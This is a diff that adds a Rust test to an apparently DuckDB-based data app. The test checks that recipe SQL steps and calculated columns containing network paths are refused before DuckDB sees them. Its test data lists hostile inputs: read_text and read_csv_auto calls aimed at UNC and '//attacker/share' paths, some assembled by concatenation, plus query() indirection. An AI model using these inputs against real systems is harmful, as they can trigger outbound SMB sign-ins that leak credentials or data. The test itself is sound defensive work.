@@ -1416,3 +1416,84 @@ fn a_sheet_longer_than_one_page_is_read_whole() {
     let loaded = stage_sources(&s, &r, &mut FakeTables { reads: 0 }, false).unwrap();
     assert_eq!(loaded[0].rows, 25_000, "every row of the sheet is staged");
 }
+
+/// HDS-088 on Windows: DuckDB looks a path up (an SMB sign-in for
+/// `\\host\share`) before its own file allowlist refuses it, so a network
+/// path in a recipe's SQL step or calculated column must be refused before
+/// DuckDB binds the query. The refusal is this app's own message, not
+/// DuckDB's "disabled by configuration", which would mean DuckDB already
+/// saw the path.
+#[test]
+fn network_paths_in_recipe_sql_are_refused_before_duckdb_sees_them() {
+    let f = fixture();
+    let readers = [
+        r"read_text('\\attacker\share\x')".to_string(),
+        "read_text('//attacker/share/x')".to_string(),
+        r"read_csv_auto(['local.csv', '\\?\UNC\attacker\share\x.csv'])".to_string(),
+        r"'\??\UNC\attacker\share\x.csv'".to_string(),
+        "read_text(concat('//attacker', '/share/x'))".to_string(),
+        "read_text('//attacker/share/' || 'x')".to_string(),
+        "query_table('t')".to_string(),
+        "query('SELECT 1')".to_string(),
+    ];
+    let s = session();
+    for reader in &readers {
+        for kind in [
+            StepKind::Sql {
+                query: format!("SELECT input.*, t.* FROM input, {reader} AS t"),
+            },
+            StepKind::Calculated {
+                name: "leak".into(),
+                expression: format!("(SELECT count(*) FROM {reader})"),
+            },
+        ] {
+            let r = recipe(&f, vec![kind.clone()]);
+            let states = analyze(&s, &r);
+            let message = states
+                .last()
+                .and_then(|st| st.error.clone())
+                .unwrap_or_else(|| panic!("{kind:?} was allowed: {states:?}"));
+            assert!(
+                !message.contains("disabled by configuration"),
+                "{kind:?}: DuckDB saw the path: {message}"
+            );
+            assert!(
+                message.contains("only files on this computer's own disks")
+                    || message.contains("computed when it runs")
+                    || message.contains("SQL or a table name held in text"),
+                "{kind:?}: {message}"
+            );
+            for e in [
+                preview(&s, &r, At::End, 10).expect_err("preview"),
+                preview(&session(), &r, At::End, 10).expect_err("fresh preview"),
+            ] {
+                assert!(
+                    !e.to_string().contains("disabled by configuration"),
+                    "{kind:?}: {e}"
+                );
+            }
+            let count = count_rows(&s, &r, At::End).expect_err("count");
+            assert!(
+                !count.to_string().contains("disabled by configuration"),
+                "{count}"
+            );
+        }
+    }
+    // Text that only looks like a path in a filter value or a calculated
+    // column is data, not a file: it still works.
+    let r = recipe(
+        &f,
+        vec![
+            StepKind::Calculated {
+                name: "link".into(),
+                expression: r"'\\server\share\' || customer_id::VARCHAR".into(),
+            },
+            StepKind::Sql {
+                query: "SELECT * FROM input WHERE link <> 'https://example.com' AND link NOT LIKE '//%'".into(),
+            },
+        ],
+    );
+    let states = analyze(&s, &r);
+    assert!(states.iter().all(|st| st.error.is_none()), "{states:?}");
+    assert_eq!(rows(&s, &r, At::End).len(), 7);
+}
